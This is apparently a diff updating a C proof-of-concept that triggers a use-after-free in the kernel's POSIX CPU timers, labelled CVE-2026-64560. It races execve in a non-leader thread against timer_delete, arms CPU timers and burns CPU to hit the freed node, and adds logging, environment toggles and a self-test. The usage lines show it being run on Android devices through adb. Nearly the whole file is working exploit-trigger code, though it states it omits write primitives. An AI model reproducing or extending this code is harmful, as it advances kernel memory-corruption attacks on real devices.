@@ -1,22 +1,20 @@
-/* cve_2026_64560_race.c —— CVE-2026-64560 纯触发探针 v3（不写原语、不做堆风水）
+/* cve_2026_64560_race.c —— CVE-2026-64560 纯触发探针 v4（调试版，不写原语）
  *
- * v3 相对 v2 的两处改进（对应文档 §7 的第 1、2 条）：
- *   1) **不再猜 timer_t 编码**：直接把 `timer_create()` 返回的原始 handle
- *      以字符串形式传给 exec 后的新映像；同时在 helper 里对 handle 做
- *      `timer_gettime()` 自检，打印它是否被 exec 继承、delete 的 errno。
- *   2) **DELAY_US 参数化**：helper 在 delete 前先 sleep 指定微秒，
- *      用来对齐「旧 leader 的 sighand 已被 de_thread 清空」的时机。
+ * v4 目标（对应文档 §8 的第 1~3 步）：
+ *   1) 子进程里打印 timer_create / pthread_create 的返回值；
+ *   2) helper 每一步都打印，并用 env 开关分别关掉 timer_gettime / 兜底扫描，
+ *      用来二分定位 v3 里那个 segfault；
+ *   3) 新增 --selftest：在**同一个进程内** create 一个定时器拿到真实 handle，
+ *      再走一遍 helper 的调用序列（不 exec），验证调用本身没问题。
  *
- * 机理（4.14，kernel/time/posix-cpu-timers.c:370）：
- *   posix_cpu_timer_del() 用缓存的 timer->it.cpu.task（旧 leader）去
- *   lock_task_sighand()；非 leader exec 触发 de_thread() 换 leader 后，
- *   旧 leader 的 sighand 为 NULL ⇒ list_del 被跳过，但对象随后被释放
- *   ⇒ 已释放节点仍挂在 signal->cpu_timers 上（UAF）。
+ * 注意：execve 现在传 `environ`，这样 `DELAY_US` / `GETTIME` / `SWEEP` 等 env
+ *       才能被 exec 后的映像读到。
  *
  * 用法：
- *   adb shell 'cd /data/local/tmp && ./cve_64560'
- *   adb shell 'cd /data/local/tmp && ROUNDS=200 CHILDREN=8 DELAY_US=5000 ./cve_64560'
- *   adb shell 'cd /data/local/tmp && ./cve_64560 --helper <handle> <delay_us>'
+ *   ./cve_64560 --selftest                  # 真实 handle，不 exec
+ *   ./cve_64560 --helper 123 0              # 非法 handle（定位 segfault）
+ *   ./cve_64560 --helper <真实handle> 0      # 真实 handle（从 --selftest 输出里抄）
+ *   ROUNDS=200 CHILDREN=8 DELAY_US=5000 ./cve_64560
  */
 #define _GNU_SOURCE
 #include <errno.h>
@@ -29,6 +27,7 @@
 #include <unistd.h>
 #include <sys/wait.h>
 
+extern char **environ;
 static char g_self[256];
 
 static void burn_cpu_ms(int ms) {
@@ -42,39 +41,45 @@ static void burn_cpu_ms(int ms) {
     }
 }
 
-/* exec 后的新映像 */
-static int helper_main(unsigned long handle, int delay_us) {
-    struct sigevent sev;
+static int env_on(const char *k, int dflt) {
+    const char *v = getenv(k);
+    if (!v) return dflt;
+    return atoi(v);
+}
+
+/* 复用：对给定 handle 走 helper 的调用序列 */
+static int helper_body(unsigned long handle, int delay_us, const char *tag) {
     struct itimerspec probe;
-    memset(&sev, 0, sizeof(sev));
-    sev.sigev_notify = SIGEV_NONE;
+    memset(&probe, 0, sizeof(probe));
 
-    if (delay_us > 0) usleep((useconds_t)delay_us);
+    fprintf(stderr, "[64560][%s] enter handle=%lu delay=%dus gettime=%d sweep=%d\n",
+            tag, handle, delay_us, env_on("GETTIME", 1), env_on("SWEEP", 0));
+    if (delay_us > 0) { usleep((useconds_t)delay_us); fprintf(stderr, "[64560][%s] slept\n", tag); }
 
-    /* --- 1) handle 自检：确认定时器是否被 exec 继承 --- */
-    errno = 0;
-    int got = (handle > 0x1000) ? timer_gettime((timer_t)handle, &probe) : -2;
-    int get_errno = errno;
+    if (env_on("GETTIME", 1) && handle > 0x1000) {
+        errno = 0;
+        int got = timer_gettime((timer_t)handle, &probe);
+        fprintf(stderr, "[64560][%s] gettime=%d errno=%d (it_value=%ld.%09ld)\n",
+                tag, got, errno, (long)probe.it_value.tv_sec, (long)probe.it_value.tv_nsec);
+    }
 
-    /* --- 2) 删除（旧 leader 已死 ⇒ 期望走 sighand==NULL 分支） --- */
     errno = 0;
     int del = timer_delete((timer_t)handle);
-    int del_errno = errno;
+    fprintf(stderr, "[64560][%s] delete=%d errno=%d\n", tag, del, errno);
 
-    fprintf(stderr, "[64560][helper] handle=%lu delay=%dus gettime=%d(errno=%d) delete=%d(errno=%d)\n",
-            handle, delay_us, got, get_errno, del, del_errno);
-
-    /* 若原始 handle 无效，再扫一遍两种常见编码（保守兜底） */
-    if (del != 0) {
+    if (del != 0 && env_on("SWEEP", 0)) {
         unsigned long base = handle >> 1;
         for (unsigned long d = 1; d <= 64; d++) {
             timer_delete((timer_t)d);
             timer_delete((timer_t)(d << 1));
-            if (base) { timer_delete((timer_t)(base + d)); }
+            if (base) timer_delete((timer_t)(base + d));
         }
+        fprintf(stderr, "[64560][%s] sweep done\n", tag);
     }
 
-    /* --- 3) 放大：再 arm 一个 CPU 定时器 + 烧 CPU，逼 run_posix_cpu_timers() --- */
+    struct sigevent sev;
+    memset(&sev, 0, sizeof(sev));
+    sev.sigev_notify = SIGEV_NONE;
     timer_t t = 0;
     if (timer_create(CLOCK_PROCESS_CPUTIME_ID, &sev, &t) == 0) {
         struct itimerspec its;
@@ -84,7 +89,26 @@ static int helper_main(unsigned long handle, int delay_us) {
     }
     burn_cpu_ms(300);
     if (t) timer_delete(t);
+    fprintf(stderr, "[64560][%s] done\n", tag);
     return 0;
+}
+
+/* 同一个进程内 create 一个定时器，拿到真实 handle，再走一遍 helper 序列 */
+static int selftest(void) {
+    struct sigevent sev;
+    memset(&sev, 0, sizeof(sev));
+    sev.sigev_notify = SIGEV_NONE;
+    timer_t t = 0;
+    errno = 0;
+    int r = timer_create(CLOCK_PROCESS_CPUTIME_ID, &sev, &t);
+    fprintf(stderr, "[64560][selftest] timer_create=%d errno=%d handle=%lu\n",
+            r, errno, (unsigned long)t);
+    if (r != 0) return 1;
+    struct itimerspec its;
+    memset(&its, 0, sizeof(its));
+    its.it_value.tv_nsec = 1000;
+    timer_settime(t, 0, &its, NULL);
+    return helper_body((unsigned long)t, 0, "selftest");
 }
 
 struct exec_arg { unsigned long handle; int delay_us; };
@@ -95,9 +119,9 @@ static void *exec_thread(void *arg) {
     snprintf(hbuf, sizeof(hbuf), "%lu", a->handle);
     snprintf(dbuf, sizeof(dbuf), "%d", a->delay_us);
     char *argv[] = { g_self, (char *)"--helper", hbuf, dbuf, NULL };
-    char *envp[] = { NULL };
-    int e=errno; execve(g_self, argv, envp); e=errno;
-    fprintf(stderr,"[64560] execve failed errno=%d (%s)\n", e, strerror(e));
+    execve(g_self, argv, environ);
+    int e = errno;
+    fprintf(stderr, "[64560][exec] execve failed errno=%d (%s)\n", e, strerror(e));
     _exit(111);
 }
 
@@ -106,28 +130,35 @@ static int child_attempt(int delay_us) {
     memset(&sev, 0, sizeof(sev));
     sev.sigev_notify = SIGEV_NONE;
 
-    timer_t t;
-    if (timer_create(CLOCK_PROCESS_CPUTIME_ID, &sev, &t) != 0) _exit(112);
-
+    timer_t t = 0;
+    errno = 0;
+    int r = timer_create(CLOCK_PROCESS_CPUTIME_ID, &sev, &t);
+    if (r != 0) {
+        fprintf(stderr, "[64560][child] timer_create failed errno=%d\n", errno);
+        _exit(112);
+    }
     struct itimerspec its;
     memset(&its, 0, sizeof(its));
-    its.it_value.tv_nsec = 1000;         /* 1us 后到期，尽快入队 */
+    its.it_value.tv_nsec = 1000;
     its.it_interval.tv_nsec = 1000;
     timer_settime(t, 0, &its, NULL);
 
     pthread_t th;
     struct exec_arg a = { .handle = (unsigned long)t, .delay_us = delay_us };
-    if (pthread_create(&th, NULL, exec_thread, &a) != 0) _exit(113);
+    int pr = pthread_create(&th, NULL, exec_thread, &a);
+    fprintf(stderr, "[64560][child] handle=%lu pthread_create=%d\n", (unsigned long)t, pr);
+    if (pr != 0) _exit(113);
 
-    for (;;) pause();                    /* exec 会杀掉本线程组其它线程 */
+    for (;;) pause();
 }
 
 int main(int argc, char **argv) {
     if (argc > 1 && strcmp(argv[1], "--helper") == 0) {
-        unsigned long h = argc > 2 ? strtoul(argv[2], NULL, 0) : 1;
+        unsigned long h = argc > 2 ? strtoul(argv[2], NULL, 0) : 0;
         int d = argc > 3 ? atoi(argv[3]) : 0;
-        return helper_main(h, d);
+        return helper_body(h, d, "helper");
     }
+    if (argc > 1 && strcmp(argv[1], "--selftest") == 0) return selftest();
 
     ssize_t n = readlink("/proc/self/exe", g_self, sizeof(g_self) - 1);
     if (n <= 0) snprintf(g_self, sizeof(g_self), "%s", "/data/local/tmp/cve_64560");
